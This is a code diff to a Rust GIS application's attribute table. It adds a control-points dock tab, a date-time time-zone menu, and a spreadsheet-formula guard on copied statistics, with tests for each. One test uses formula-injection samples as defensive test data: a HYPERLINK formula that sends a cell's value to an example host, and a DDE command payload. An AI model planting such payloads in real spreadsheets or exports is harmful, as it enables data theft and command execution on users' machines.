@@ -19,6 +19,14 @@ use crate::widgets::{small, small_for, small_for_clicked, small_local};
 use crate::{RustGisApp, icons};
 pub(crate) use cursor::take_keys;
 
+/// What the bottom dock shows in front while the control points have a tab beside the attribute table (#6340).
+#[derive(Default, Clone, Copy, PartialEq, Eq, Debug)]
+pub(crate) enum DockFront {
+    #[default]
+    Table,
+    Points,
+}
+
 #[derive(Default)]
 pub struct TableState {
     pub folder: Option<std::path::PathBuf>,
@@ -71,6 +79,13 @@ pub struct TableState {
     /// The layer and standalone table shown as the last frame ended: another shown while the
     /// table is in its window brings the window forward.
     window_showing: (Option<u32>, Option<u32>),
+    /// What the dock shows in front, and whether the control points were in it as the last frame ended (they come to the front as
+    /// they arrive).
+    pub(crate) dock_front: DockFront,
+    pub(crate) points_seen: bool,
+    /// The layer and standalone table shown as the last frame ended: another one shown while the points are in the dock comes in
+    /// front of them, however it was opened (a command, or a click in the Contents pane).
+    dock_showing: (Option<u32>, Option<u32>),
 }
 
 /// The rows selected in a standalone table: dataset rows, sorted and once each, for the table
@@ -721,6 +736,9 @@ struct ColumnStats {
     /// The layer's definition query it counted under: the count leaves out the rows it hides, so
     /// another query stops it matching.
     query: Option<String>,
+    /// The time zones of the layer's fields: the column's orders its date-times, and another's can
+    /// change which rows the definition query hides.
+    zones: Vec<Option<rustgis_engine::data::Zone>>,
     answer: Value,
     /// Just asked for: its window comes to the front, even if it was open already.
     forward: bool,
@@ -739,6 +757,7 @@ impl ColumnStats {
                     && l.dataset.features.allocation_key().ptr_eq(&self.rows)
                     && self.selection.as_ref().is_none_or(|s| *s == l.selection)
                     && self.query == l.definition_query
+                    && l.dataset.fields.iter().map(|f| f.zone).eq(self.zones.iter().copied())
             })
     }
 }
@@ -768,6 +787,7 @@ pub(crate) fn statistics_landed(app: &mut RustGisApp, landed: crate::Landed) {
         rows: l.dataset.features.allocation_key(),
         selection: (answer.get("selected").and_then(Value::as_bool) == Some(true)).then(|| l.selection.clone()),
         query: l.definition_query.clone(),
+        zones: l.dataset.fields.iter().map(|f| f.zone).collect(),
         answer,
         forward: true,
     });
@@ -1145,9 +1165,11 @@ const WAIT_FRAMES: u8 = 8;
 /// scrolled into view no widget has the keyboard, so it would be lost, or taken as shortcuts.
 /// Called before the shortcuts, by the main window's or (`in_window`) the table's own.
 pub(crate) fn hold_typing(app: &mut RustGisApp, ctx: &egui::Context, in_window: bool) {
-    // Only where the table is about to be drawn, and not once a press has moved the user on.
+    // Only where the table is about to be drawn, and not once a press has moved the user on
+    // or while the docked table is behind the control points (#6340).
     let here = in_window == (app.table.window.out && !ctx.embed_viewports());
-    if !here || app.chrome.is_some() || app.ui.backstage || !shown(app) || ctx.input(|i| i.pointer.any_pressed()) {
+    let hidden = !app.table.window.out && points_in_front(app);
+    if !here || hidden || app.chrome.is_some() || app.ui.backstage || !shown(app) || ctx.input(|i| i.pointer.any_pressed()) {
         return;
     }
     // The Tab arm needs no limit of its own: the next draw of the table takes the Tab.
@@ -1313,6 +1335,22 @@ impl CellEdit {
 /// shown, docked under the map: its rows, toolbar and cell editor. Edits run as commands. While
 /// the table is in a window of its own, [`Window`] draws it there instead.
 pub fn show(app: &mut RustGisApp, ui: &mut Ui) {
+    // The control points have a place in the same dock while the Georeference section is drawn (#6340).
+    let points = crate::analysispane::georef_points_in_dock(app, ui.ctx());
+    let showing = (app.session.table_layer, app.session.table_standalone);
+    if points && app.table.dock_showing != showing && shown(app) {
+        app.table.dock_front = DockFront::Table;
+    }
+    app.table.dock_showing = showing;
+    if points && !app.table.points_seen {
+        app.table.dock_front = DockFront::Points;
+    }
+    app.table.points_seen = points;
+    if points {
+        show_with_points(app, ui);
+        return;
+    }
+    crate::analysispane::georef_dock_left(app);
     if app.table.window.out {
         // Its window isn't drawn with no table to show: what is left of the last one goes.
         if !shown(app) {
@@ -1339,6 +1377,76 @@ pub fn show(app: &mut RustGisApp, ui: &mut Ui) {
         });
     app.ui.in_use.drawn(crate::inuse::Pane::Table, layer, panel.response.rect);
     statistics_window(app, ui.ctx());
+}
+
+/// Opens a standalone table and brings it in front (of the dock's control points, or in its window).
+pub(crate) fn open_standalone(app: &mut RustGisApp, id: u32) {
+    app.session.table_standalone = Some(id);
+    app.session.table_layer = None;
+    app.table.window.forward = true;
+    app.table.dock_front = DockFront::Table;
+}
+
+/// Whether the control points are in front of the dock now: the table, if there is one docked, is behind them and takes no keys.
+pub(crate) fn points_in_front(app: &RustGisApp) -> bool {
+    app.table.points_seen && (app.table.window.out || !shown(app) || app.table.dock_front == DockFront::Points)
+}
+
+/// The dock while the control points are in it: alone, or with the docked attribute table as a second tab. One panel either way, of
+/// the one height, so that changing tabs doesn't move the map.
+fn show_with_points(app: &mut RustGisApp, ui: &mut Ui) {
+    let docked_table = !app.table.window.out && shown(app);
+    let front_points = points_in_front(app);
+    if !front_points {
+        // The table is in front: no row of the points is under the pointer, so no mark keeps its emphasis.
+        crate::analysispane::georef_dock_left(app);
+    }
+    // The table's own upkeep runs while it is drawn; closed-table cleanup runs whenever no table is shown.
+    let parts = if docked_table && !front_points { begin(app, ui.ctx()) } else { None };
+    let table_drawn = parts.is_some();
+    if !shown(app) {
+        let _ = begin(app, ui.ctx());
+    } else if docked_table && front_points {
+        // Convert Field to Dates stays visible (with progress and Cancel) even behind Control points.
+        dates::show(app, ui.ctx());
+        // A pending Tab from the docked table does not wait behind Control points or steal later keys.
+        if let Some(tab) = app.table.tab.take() {
+            notify_unwritten(app, &stranded_text(&tab.typed), Unwritten::NoNextCell);
+        }
+        // Keys queued for the table before Control points came in front are dropped, not run when it returns.
+        app.table.keys.clear();
+    }
+    let t = Tokens::get(ui.ctx());
+    let pass = ui.ctx().cumulative_pass_nr();
+    let layer = ui.layer_id();
+    let panel = egui::Panel::bottom("attribute_table")
+        .resizable(true)
+        .default_size(250.0)
+        .size_range(120.0..=600.0)
+        .frame(egui::Frame::NONE.fill(t.pane))
+        .show(ui, |ui| {
+            let rect = ui.available_rect_before_wrap();
+            let mut body = ui.new_child(egui::UiBuilder::new().max_rect(rect).layout(*ui.layout()));
+            if docked_table {
+                body.horizontal(|ui| {
+                    for (front, label) in [(DockFront::Points, tl!("Control points")), (DockFront::Table, tl!("Attribute table"))] {
+                        if ui.selectable_label(app.table.dock_front == front, label).clicked() {
+                            app.table.dock_front = front;
+                        }
+                    }
+                });
+            }
+            if front_points {
+                crate::analysispane::georef_dock_contents(app, &mut body);
+            } else if let Some((keys, layer_id)) = parts {
+                contents(app, &mut body, keys, layer_id, &t, pass, false);
+            }
+            ui.advance_cursor_after_rect(rect);
+        });
+    if table_drawn {
+        app.ui.in_use.drawn(crate::inuse::Pane::Table, layer, panel.response.rect);
+        statistics_window(app, ui.ctx());
+    }
 }
 
 /// The table's window, while it is out, and then a move asked for. A table opened while it is
@@ -1917,6 +2025,7 @@ fn contents(app: &mut RustGisApp, ui: &mut Ui, keys: Vec<egui::Key>, layer_id: O
     // A column to start renaming; and the rename box closed: with the field and the name
     // typed, or `None` when Escape left it as it was.
     let mut rename_column: Option<usize> = None;
+    let mut time_zone: Option<(usize, Option<rustgis_engine::data::Zone>)> = None;
     let mut renamed: Option<Option<(String, String)>> = None;
     // A cell double-clicked in a column whose name finds another field.
     let mut by_other_name = false;
@@ -2070,6 +2179,30 @@ fn contents(app: &mut RustGisApp, ui: &mut Ui, keys: Vec<egui::Key>, layer_id: O
                                     convert = Some((i, "datetime"));
                                     ui.close();
                                 }
+                            }
+                            // Changes no value, so a layer read in place takes it too.
+                            if fd.ty == rustgis_engine::data::FieldType::DateTime && named {
+                                ui.separator();
+                                use rustgis_engine::data::Zone;
+                                let rows = 1 + Zone::all().count();
+                                crate::widgets::filter_submenu(ui, tl!("Time Zone"), crate::widgets::FilterOf::Other, rows, |ui, list| {
+                                    let own = rustgis_engine::cmd::edit::system_time_zone();
+                                    let all = own.into_iter().chain(Zone::all().filter(|z| Some(*z) != own)).map(Some);
+                                    for zone in std::iter::once(None).chain(all) {
+                                        let name = zone.map_or_else(|| tl!("Not set (UTC)"), Zone::name);
+                                        // `new york` finds `America/New_York`.
+                                        if !list.keeps(&name.replace('_', " ")) && !list.keeps(name) {
+                                            continue;
+                                        }
+                                        if ui.selectable_label(fd.zone == zone, name).clicked() {
+                                            time_zone = (fd.zone != zone).then_some((i, zone));
+                                            ui.close();
+                                        }
+                                    }
+                                })
+                                .on_hover_text(tl!(
+                                    "The zone of the date-times without one, read where they have to be one moment. The values stay as written."
+                                ));
                             }
                             ui.separator();
                             // A layer read in place refuses the edit, as it does Rename Column.
@@ -2355,6 +2488,7 @@ fn contents(app: &mut RustGisApp, ui: &mut Ui, keys: Vec<egui::Key>, layer_id: O
     // Only the dialog's background scan takes a copy, and only when it opens.
     let convert = convert.and_then(|(i, ty)| field_name(i).map(|name| (i, ty, name, (!streamed).then(|| ds.clone()))));
     let delete_field = delete_field.and_then(field_name);
+    let time_zone = time_zone.and_then(|(i, zone)| field_name(i).map(|name| (name, zone)));
     let rename_column =
         rename_column.and_then(|i| ds.fields.get(i).map(|fd| (i, fd.name.clone(), fd.display().to_string(), ds.fields.clone())));
     // A rename kept with the column shown as it was runs nothing: no Undo step for it.
@@ -2398,6 +2532,9 @@ fn contents(app: &mut RustGisApp, ui: &mut Ui, keys: Vec<egui::Key>, layer_id: O
                 let _ = app.run("edit.convertField", params);
             }
         }
+    }
+    if let Some((name, zone)) = time_zone {
+        let _ = app.run("edit.fieldTimeZone", target(json!({"field": name, "zone": zone})));
     }
     if by_other_name {
         app.session.notify(shadowed().to_string(), true);
@@ -2573,7 +2710,8 @@ fn statistics_window(app: &mut RustGisApp, ctx: &egui::Context) {
             ui.add_space(4.0);
             if ui.button(tl!("Copy")).clicked() {
                 // The values as the answer holds them, not as the window rounds them, for a spreadsheet.
-                ui.ctx().copy_text(stats_tsv(&lines));
+                let numeric = st.answer.get("kind").and_then(Value::as_str) == Some("number");
+                ui.ctx().copy_text(stats_tsv(&lines, numeric));
             }
         });
     if let Some(shown) = shown.filter(|_| forward) {
@@ -2585,10 +2723,15 @@ fn statistics_window(app: &mut RustGisApp, ctx: &egui::Context) {
 }
 
 /// The statistics as tab-separated lines, one per statistic: a tab or line break inside a name
-/// or value (a text column's minimum, say) becomes a space so it can't split the pasted table.
-fn stats_tsv(lines: &[(String, String, String)]) -> String {
-    let cell = |s: &str| s.replace(['\t', '\r', '\n'], " ");
-    let text: Vec<String> = lines.iter().map(|(n, _, full)| format!("{}\t{}", cell(n), cell(full))).collect();
+/// or value (a text column's minimum, say) becomes a space so it can't split the pasted table,
+/// and formula-like text values get CSV export's leading apostrophe guard while numeric columns'
+/// computed numbers stay unguarded.
+fn stats_tsv(lines: &[(String, String, String)], numeric: bool) -> String {
+    let cell = |s: &str, guard: bool| {
+        let clean = s.replace(['\t', '\r', '\n'], " ");
+        if guard && rustgis_engine::data::io::csv_needs_guard(s) { format!("'{clean}") } else { clean }
+    };
+    let text: Vec<String> = lines.iter().map(|(n, _, full)| format!("{}\t{}", cell(n, true), cell(full, !numeric))).collect();
     text.join("\n")
 }
 
@@ -5399,6 +5542,52 @@ mod tests {
         }
     }
 
+    /// Time Zone in a date-time column's menu finds a zone by typing and sets it on a standalone
+    /// table's field, an undo step; other columns have no such row.
+    #[test]
+    fn a_date_time_columns_menu_sets_its_time_zone() {
+        use rustgis_engine::data::{Field, FieldType, GeometryType, Zone};
+        let mut app = RustGisApp::new(rustgis_engine::Session::new(rustgis_engine::Project::default()));
+        let mut ds =
+            Dataset::new("log", GeometryType::None, vec![Field::new("seen", FieldType::DateTime), Field::new("day", FieldType::Date)]);
+        ds.push(None, vec![V::parse("2026-03-05T14:30:00", FieldType::DateTime), V::Null]);
+        app.session.table_standalone = Some(app.session.project.add_table(ds));
+        let steps = app.session.undo_depth();
+        let mut h = egui_kittest::Harness::builder().with_size(vec2(1400.0, 1000.0)).with_max_steps(64).build_ui_state(
+            |ui, app: &mut RustGisApp| {
+                app.logic(&ui.ctx().clone());
+                show(app, ui);
+            },
+            app,
+        );
+        h.run_steps(4);
+        h.get_by_label("day").click_secondary();
+        h.run_steps(2);
+        h.get_by_label("Rename Column…");
+        assert!(h.query_by_label_contains("Time Zone").is_none(), "a date has no time to place");
+        h.key_press(egui::Key::Escape);
+        h.run_steps(2);
+        h.get_by_label("seen").click_secondary();
+        h.run_steps(2);
+        h.get_by_label_contains("Time Zone").click();
+        h.run_steps(4);
+        h.get_by_role_and_label(egui::accesskit::Role::TextInput, "Search").click();
+        h.run_steps(2);
+        h.event(egui::Event::Text("new york".into()));
+        h.run_steps(4);
+        assert!(h.query_by_label("Asia/Tokyo").is_none(), "filtered out");
+        h.get_by_label("America/New_York").click();
+        let end = std::time::Instant::now() + std::time::Duration::from_secs(60);
+        h.run_steps(2);
+        while crate::readjob::under_way(h.state()).is_some() {
+            assert!(std::time::Instant::now() < end, "the time zone never landed");
+            std::thread::sleep(std::time::Duration::from_millis(5)); // test-wait: the worker's completion is delivered by a real frame
+            h.run_steps(1);
+        }
+        assert_eq!(h.state().session.project.tables[0].dataset.fields[0].zone, Zone::find("America/New_York"));
+        assert_eq!(h.state().session.undo_depth(), steps + 1);
+    }
+
     /// Rename Column… in a header's menu opens its name for typing: Enter shows the column by the
     /// new name, the field and the sort by it kept; Undo shows the field's name again; Escape and
     /// a rename left as it was change nothing and leave no Undo step.
@@ -6117,10 +6306,29 @@ mod tests {
     fn a_tab_or_line_break_in_a_text_value_keeps_one_copied_line_per_statistic() {
         let text = json!({"kind": "text", "count": 2, "nulls": 0, "distinct": 2, "min": "a\tb", "max": "c\r\nd"});
         let lines = stats_lines(&text);
-        let copied = stats_tsv(&lines);
+        let copied = stats_tsv(&lines, false);
         assert_eq!(copied.lines().count(), lines.len());
         assert!(copied.lines().all(|l| l.matches('\t').count() == 1), "{copied}");
         assert!(copied.contains("a b") && copied.contains("c  d"), "{copied}");
+    }
+
+    #[test]
+    fn statistics_copy_guards_spreadsheet_formulas_and_keeps_ordinary_numbers() {
+        let formula = r#"=HYPERLINK("https://example.com/?x="&A1,"Lake Baikal")"#;
+        let text = json!({"kind": "text", "count": 3, "nulls": 0, "distinct": 3, "min": formula, "max": "+CMD|' /C calc'!A0"});
+        let copied = stats_tsv(&stats_lines(&text), false);
+        assert!(copied.contains(&format!("Minimum\t'{formula}")), "{copied}");
+        assert!(copied.contains("Maximum\t'+CMD|' /C calc'!A0"), "{copied}");
+        let leading_tab = json!({"kind": "text", "count": 2, "nulls": 0, "distinct": 2, "min": "\t=1+1", "max": "@SUM(A1)"});
+        let copied = stats_tsv(&stats_lines(&leading_tab), false);
+        assert!(copied.contains("Minimum\t' =1+1"), "{copied}");
+        assert!(copied.contains("Maximum\t'@SUM(A1)"), "{copied}");
+        let numbers = json!({"kind": "number", "count": 2, "nulls": 0, "skipped": 0, "sum": -0.123_456_789_012_345_66_f64,
+            "mean": -21.25, "min": -9_007_199_254_740_993_i64, "max": 7.5, "stdDev": 28.75});
+        let copied = stats_tsv(&stats_lines(&numbers), true);
+        assert!(copied.contains("Sum\t-0.12345678901234566"), "{copied}");
+        assert!(copied.contains("Minimum\t-9007199254740993"), "{copied}");
+        assert!(copied.contains("Maximum\t7.5"), "{copied}");
     }
 
     #[test]
@@ -6183,6 +6391,7 @@ mod tests {
             rows: st.rows.clone(),
             selection: st.selection.clone(),
             query: st.query.clone(),
+            zones: st.zones.clone(),
             answer: Value::Null,
             forward: false,
         };
@@ -6197,6 +6406,27 @@ mod tests {
         app.session.opened += 1;
         prune_views(&mut app);
         assert!(app.table.stats.is_none());
+    }
+
+    /// A time zone set on the column can change which of its date-times is first: what was counted
+    /// before isn't shown, however the zone was set.
+    #[test]
+    fn statistics_of_a_column_whose_time_zone_changed_are_not_kept() {
+        use rustgis_engine::data::{Field, FieldType, GeometryType, Zone};
+        let mut app = RustGisApp::with_sample();
+        let ds =
+            Dataset::new("log", GeometryType::Point, vec![Field::new("seen", FieldType::DateTime), Field::new("at", FieldType::DateTime)]);
+        rustgis_engine::cmd::layer::add_dataset(&mut app.session, ds);
+        let id = app.session.map().layer_by_name("log").map(|l| l.id).unwrap();
+        let answer = app.run("table.statistics", json!({"layer": id, "field": "seen"})).unwrap();
+        statistics_landed(&mut app, crate::Landed::Ran(Ok(answer)));
+        // Another field's too: the definition query may read it.
+        for field in [0, 1] {
+            assert!(app.table.stats.as_ref().unwrap().of(&app, Some(id)));
+            app.session.map_mut().layer_mut(id).unwrap().dataset.fields[field].zone = Zone::find("Asia/Tokyo");
+            assert!(!app.table.stats.as_ref().unwrap().of(&app, Some(id)));
+            app.session.map_mut().layer_mut(id).unwrap().dataset.fields[field].zone = None;
+        }
     }
 
     /// Of two columns of one name, Statistics… counts the one chosen, by its place.
@@ -6575,5 +6805,124 @@ mod tests {
         let d = &h.state().dialogs;
         assert_eq!((d.open, d.layer.as_str(), d.a.as_str()), (Some("calculateField"), "Cities", "Pop"));
         assert_eq!(d.field_layer.map(|(id, _)| id), Some(cities));
+    }
+
+    fn georef_dock_harness(app: RustGisApp) -> egui_kittest::Harness<'static, RustGisApp> {
+        let mut fonts = false;
+        egui_kittest::Harness::builder().with_size(vec2(1200.0, 900.0)).build_ui_state(
+            move |ui, app: &mut RustGisApp| {
+                if !fonts {
+                    crate::theme::install_fonts(ui.ctx(), &[], None);
+                    fonts = true;
+                    return;
+                }
+                crate::analysispane::workflows(app, ui, &Tokens::light());
+                show(app, ui);
+            },
+            app,
+        )
+    }
+
+    fn app_with_georef_points() -> RustGisApp {
+        let mut app = RustGisApp::with_sample();
+        let grid = "bmNvbHMgMgpucm93cyAyCnhsbGNvcm5lciAwCnlsbGNvcm5lciAwCmNlbGxzaXplIDEKTk9EQVRBX3ZhbHVlIC05OTk5CjEgMgozIDQK";
+        app.run("layer.addDataBytes", json!({"fileName": "grid.asc", "data": grid})).unwrap();
+        app.run_ui("ui.georeference", &json!({"layer": "grid"})).unwrap();
+        app.workflow.georef.push((true, ["0".into(), "0".into(), "10".into(), "50".into()]));
+        app
+    }
+
+    /// Reopening the same standalone table from Contents/Catalog brings it in front of Control points.
+    #[test]
+    fn reopening_same_standalone_table_brings_it_in_front_of_control_points() {
+        let mut app = app_with_georef_points();
+        let added = app.run("layer.addDataText", json!({"fileName": "sites.csv", "text": "Name\nAlpha\n"})).unwrap();
+        let tid = added["id"].as_u64().unwrap() as u32;
+        open_standalone(&mut app, tid);
+        let mut h = georef_dock_harness(app);
+        h.run_steps(3);
+        assert_eq!(h.state().table.dock_front, DockFront::Points, "points arrive in front");
+        open_standalone(h.state_mut(), tid);
+        h.run_steps(3);
+        assert_eq!(h.state().table.dock_front, DockFront::Table, "reopening the same standalone table brings it in front");
+    }
+
+    /// Closing a docked table while Control points is in front discards its cell draft and reports unwritten buffered text.
+    #[test]
+    fn closing_table_behind_control_points_discards_draft_and_notifies() {
+        let mut app = app_with_georef_points();
+        app.run("table.open", json!({"layer": "Cities"})).unwrap();
+        let view = showing(&app).unwrap();
+        let schema = app.session.map().layer_by_name("Cities").unwrap().dataset.fields.clone();
+        app.table.editing = Some(CellEdit {
+            view,
+            fid: 1,
+            col: 0,
+            schema,
+            table_instance: None,
+            text: "draft".into(),
+            was: "old".into(),
+            touched: true,
+            focus: false,
+            early: None,
+            typed: vec![egui::Event::Text("lost".into())],
+            waited: 0,
+            place: Some(0),
+        });
+        let mut h = georef_dock_harness(app);
+        h.run_steps(3);
+        assert_eq!(h.state().table.dock_front, DockFront::Points);
+        h.state_mut().run("table.close", Value::Null).unwrap();
+        h.run_steps(2);
+        assert!(h.state().table.editing.is_none(), "closing drops the draft even behind Control points");
+        assert!(h.state().session.notices.iter().any(|n| n.text.contains("lost")), "buffered unwritten text is reported");
+    }
+
+    /// Convert Field to Dates stays visible while Control points is in front of the dock.
+    #[test]
+    fn convert_dates_dialog_stays_visible_while_control_points_are_in_front() {
+        use rustgis_engine::data::{FieldType, GeometryType};
+        let mut app = app_with_georef_points();
+        let mut ds = Dataset::new("Events", GeometryType::Point, vec![Field::new("When", FieldType::Text)]);
+        ds.push(None, vec![V::Text("2026-01-15".into())]);
+        let lid = app.session.map_mut().add_dataset(ds.clone());
+        app.session.table_layer = Some(lid);
+        let view = showing(&app).unwrap();
+        app.table.opened = app.session.opened;
+        app.table.dates = Some(dates::Dialog::new(view, None, ds, 0, "date", json!({"layer": lid, "field": "When"})));
+        let mut h = georef_dock_harness(app);
+        h.run_steps(4);
+        assert_eq!(h.state().table.dock_front, DockFront::Points);
+        assert!(
+            h.query_by_label("Choose what the text means. Dates are never guessed.").is_some(),
+            "Convert Field to Dates remains drawn while Control points are in front"
+        );
+    }
+
+    /// A pending Tab in a docked table behind Control points is ended and does not steal keys via `hold_typing`.
+    #[test]
+    fn pending_tab_behind_control_points_does_not_capture_keys() {
+        let mut app = app_with_georef_points();
+        app.run("table.open", json!({"layer": "Cities"})).unwrap();
+        let view = showing(&app).unwrap();
+        let mut h = georef_dock_harness(app);
+        h.run_steps(3);
+        assert_eq!(h.state().table.dock_front, DockFront::Points);
+        h.state_mut().table.tab =
+            Some(Tab { view, table_instance: None, fid: 1, col: 0, back: false, typed: vec![egui::Event::Text("abc".into())] });
+        // While Control points are in front of a docked table, hold_typing leaves key events alone.
+        let ctx = h.ctx.clone();
+        ctx.input_mut(|i| i.events.push(egui::Event::Text("x".into())));
+        hold_typing(h.state_mut(), &ctx, false);
+        assert!(
+            h.ctx.input(|i| i.events.iter().any(|e| matches!(e, egui::Event::Text(s) if s == "x"))),
+            "hold_typing must not steal keys while the docked table is behind Control points"
+        );
+        // Drawing the dock with Control points in front clears the pending Tab, queued table keys, and reports stranded text.
+        h.state_mut().table.keys.push(egui::Key::ArrowDown);
+        h.run_steps(2);
+        assert!(h.state().table.tab.is_none());
+        assert!(h.state().table.keys.is_empty(), "queued table keys are dropped while Control points are in front");
+        assert!(h.state().session.notices.iter().any(|n| n.text.contains("abc")));
     }
 }
